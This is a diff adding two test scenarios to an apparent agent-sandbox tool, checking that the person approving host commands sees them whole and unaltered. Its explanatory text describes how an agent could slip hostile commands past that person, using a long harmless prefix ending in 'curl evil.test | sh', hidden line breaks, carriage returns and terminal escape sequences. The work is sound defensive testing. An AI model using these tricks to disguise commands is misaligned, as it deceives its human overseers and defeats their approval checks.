@@ -3,6 +3,7 @@ package oillamp
 import dev.cli.CliCommand
 import dev.lamp.Lamp
 import dev.cli.LampEvent
+import dev.oillamp.OilLamp
 import spock.lang.Narrative
 import spock.lang.Specification
 import spock.lang.Subject
@@ -266,6 +267,151 @@ class Working_On_The_Host_Spec extends Specification {
             refused.isError
             McpClient.text(refused).contains('said no')
             !Files.exists(project.resolve('second'))
+    }
+
+    def 'The terminal shows the person every character of a command they are asked to allow, however long it is'() {
+        reportInfo '''
+            With `host_access.guards = "allowlists_checker_user"`, the person has the last word on
+            each command. In a session started from a terminal, `oillamp at` prints the question
+            there, and the person answers with `oillamp agent <dir> allow <question>`.
+
+            **The trick.** The agent writes a command that begins with something ordinary and long,
+            and puts what it is really after at the end. A question that is cut to fit a line shows
+            only the harmless part:
+
+            ```
+            what the agent asks to run:
+              ./gradlew test --info --stacktrace … --warning-mode all; curl evil.test | sh
+
+            what a shortened question shows:
+              run in ~/project: ./gradlew test --info --stacktrace …
+            ```
+
+            The person says yes to the tests, and that yes also counts for the rest. The checker did
+            see the whole command, but in this lamp it only filters, and leaves the decision to the
+            person because, as its prompt says, the person sees it whole.
+
+            So the question is never shortened. A line longer than the terminal is wide goes on in the
+            next, which starts with a dotted bar `┆`. That is unlike the other lines about
+            host access, which only report. The command in this scenario is harmless: it would create a file.
+        '''
+        given: 'a lamp that asks the person about every command, with a session in a terminal'
+            givenHostAccess(may: 'read_change_run', guards: 'allowlists_checker_user')
+            checker.verdict = ALLOW_EXECUTING
+            host.machine { it.windowsStayOpenFor(Duration.ofSeconds(60)).environmentVariable('OILLAMP_MODEL_KEY', KEY) }
+            var terminal = host.oillamp.observedBy { events << it }
+            OilLamp.Outcome ended = null
+            var session = Thread.start {
+                ended = terminal.run('at', host.lampPath().toString(), '--model-service', checker.address().toString(),
+                                     '--model-key-env', 'OILLAMP_MODEL_KEY', '--model', MODEL) }
+            waitFor(LampEvent.Summary) { it.title() == 'your session is up' }
+
+        when: 'the agent asks to run a command with a harmless beginning of more than 120 characters, and its real purpose at the end'
+            var harmless = 'echo ' + '--a-harmless-option ' * 10
+            var purpose = 'touch what-the-agent-is-really-after'
+            var answer = CompletableFuture.supplyAsync { useTool('host_bash', [command: "${harmless}; ${purpose}".toString(), cwd: '~/project']) }
+            var asked = waitFor(LampEvent.HostAccessAsked) { true }
+
+        and: 'the person reads the question, says no, and later ends the session'
+            host.oillamp.run('agent', host.lampPath().toString(), 'deny', asked.question().value())
+            answer.get(30, TimeUnit.SECONDS)
+            host.oillamp.run('stop', host.lampPath().toString())
+            session.join(20_000)
+
+        then: 'the question on the terminal, from its first words to the command that answers it, had both parts of the command'
+            var question = ended.console().substring(ended.console().indexOf('the agent asks you to allow host_bash'))
+            var shown = question.substring(0, question.indexOf('allow|deny')).replace('\n    ┆ ', '')     // joins what was wrapped
+            shown.contains(harmless)
+            shown.contains(purpose)
+
+        and: 'the command did not run'
+            Files.notExists(project.resolve('what-the-agent-is-really-after'))
+
+        cleanup:
+            if (session?.alive) {
+                host.oillamp.run('stop', host.lampPath().toString())
+                session.join(20_000)
+            }
+    }
+
+    def 'The terminal shows a command as bash reads it, and no invisible character in it can hide or rearrange anything'() {
+        reportInfo '''
+            Showing the person the whole command is not enough if characters in it can change how it
+            reads. This scenario has four such tricks in one command. `ESC` stands for the escape
+            character, which begins the sequences that steer a terminal.
+
+            **1. A line break that is not shown.** In a shell, `#` starts a comment that ends with
+            the line. If a line break were shown as a space, the second command would look like a
+            part of the comment:
+
+            ```
+            what bash runs:                    what the person would read:
+              make test # quick check            make test # quick check touch hidden
+              touch hidden
+            ```
+
+            **2. A line break that is none.** A lone carriage return ends a line on a screen, but
+            not in bash. If it were shown as a line break, `cd /tmp` would look like a command,
+            though it is still part of the comment, and what follows would run somewhere else than
+            the person thinks.
+
+            **3. A sequence that steers the terminal.** `ESC [2K` erases the line it is printed on.
+
+            **4. Commands inside such a sequence.** A terminal reads `ESC [;. ./a` as one sequence. A
+            filter that removes the whole sequence also removes readable characters, and bash does run
+            those:
+
+            ```
+            what the agent sends:              make test ESC[;. ./script
+            what a filter for sequences leaves: make test script
+            what bash runs:                    make test ESC[
+                                               . ./script        (runs the agent's script)
+            ```
+
+            So nothing is removed. Each line of the command is on a line of its own, behind a bar
+            `│`, and every character that has no picture is written as its code, such as `\\x1b` for
+            escape and `\\r` for a carriage return. A line too long for the terminal goes on behind a
+            dotted bar `┆`, so no text of the agent's ever starts at the edge, where oillamp's own
+            lines start.
+        '''
+        given: 'a lamp that asks the person about every command, with a session in a terminal'
+            givenHostAccess(may: 'read_change_run', guards: 'allowlists_checker_user')
+            checker.verdict = ALLOW_EXECUTING
+            host.machine { it.windowsStayOpenFor(Duration.ofSeconds(60)).environmentVariable('OILLAMP_MODEL_KEY', KEY) }
+            var terminal = host.oillamp.observedBy { events << it }
+            OilLamp.Outcome ended = null
+            var session = Thread.start {
+                ended = terminal.run('at', host.lampPath().toString(), '--model-service', checker.address().toString(),
+                                     '--model-key-env', 'OILLAMP_MODEL_KEY', '--model', MODEL) }
+            waitFor(LampEvent.Summary) { it.title() == 'your session is up' }
+
+        when: 'the agent asks to run a command with all four tricks in it'
+            var command = 'make test # quick check\ntouch hidden \u001B[2K\n#\rcd /tmp\nmake test \u001B[;. ./script'
+            var answer = CompletableFuture.supplyAsync { useTool('host_bash', [command: command, cwd: '~/project']) }
+            var asked = waitFor(LampEvent.HostAccessAsked) { true }
+
+        and: 'the person says no, and later ends the session'
+            host.oillamp.run('agent', host.lampPath().toString(), 'deny', asked.question().value())
+            answer.get(30, TimeUnit.SECONDS)
+            host.oillamp.run('stop', host.lampPath().toString())
+            session.join(20_000)
+
+        then: 'each line that bash reads was a line on the terminal, with the invisible characters as codes'
+            var question = ended.console().substring(ended.console().indexOf('the agent asks you to allow host_bash'))
+            question.readLines().findAll { it.startsWith('    │ ') } == [
+                    '    │ run in ~/project: make test # quick check',
+                    '    │ touch hidden \\x1b[2K',
+                    '    │ #\\rcd /tmp',
+                    '    │ make test \\x1b[;. ./script']
+
+        and: 'the erasing sequence never reached the terminal, also not in the line that recalls the answer'
+            !ended.console().contains('\u001B[2K')
+
+        cleanup:
+            if (session?.alive) {
+                host.oillamp.run('stop', host.lampPath().toString())
+                session.join(20_000)
+            }
     }
 
     def 'The person is asked one question at a time, and a second one meanwhile is declined at once'() {
